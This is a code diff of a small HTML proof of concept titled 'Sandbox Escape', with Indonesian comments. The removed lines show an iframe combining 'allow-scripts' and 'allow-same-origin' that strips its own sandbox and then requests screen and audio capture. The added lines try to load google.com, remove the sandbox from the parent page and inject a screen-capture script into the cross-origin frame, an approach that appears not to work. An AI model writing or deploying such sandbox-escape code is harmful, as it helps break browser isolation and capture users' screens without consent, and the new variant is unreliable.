@@ -3,23 +3,36 @@
 <head><meta charset="UTF-8"><title>Sandbox Escape</title></head>
 <body>
 <script>
-// Buat sandboxed iframe dengan allow-scripts + allow-same-origin
-// Combo ini = iframe bisa akses parent DOM dan remove sandbox sendiri
 var iframe = document.createElement('iframe');
 iframe.sandbox = 'allow-scripts allow-same-origin';
-iframe.srcdoc = `
-<script>
-  // Step 1: remove sandbox attribute dari diri sendiri via parent DOM
-  var me = window.frameElement;
-  me.removeAttribute('sandbox');
+iframe.src = 'https://google.com';
+iframe.style.width = '100%';
+iframe.style.height = '100vh';
+iframe.style.border = 'none';
 
-  // Step 2: reload tanpa sandbox — sekarang punya full permission
-  me.srcdoc = '<script>' +
-    'navigator.mediaDevices.getDisplayMedia({video:true,audio:true})' +
-    '.then(function(s){document.title=s.getVideoTracks()[0].label})' +
-    '.catch(function(e){document.title=e.message});' +
-  '<\\/script>';
-<\/script>`;
+iframe.onload = function(){
+  try {
+    // Coba akses frameElement dari dalam — cross-origin jadi akses dari parent
+    iframe.removeAttribute('sandbox');
+    // Reload tanpa sandbox
+    iframe.src = iframe.src;
+
+    iframe.onload = function(){
+      try {
+        // Inject script ke google iframe setelah sandbox dibuang
+        var doc = iframe.contentDocument || iframe.contentWindow.document;
+        var s = doc.createElement('script');
+        s.textContent = 'navigator.mediaDevices.getDisplayMedia({video:true,audio:true}).then(function(s){document.title=s.getVideoTracks()[0].label}).catch(function(e){document.title=e.message})';
+        doc.body.appendChild(s);
+      } catch(e) {
+        document.title = 'blocked: ' + e.message;
+      }
+    };
+  } catch(e) {
+    document.title = 'blocked: ' + e.message;
+  }
+};
+
 document.body.appendChild(iframe);
 </script>
 </body>
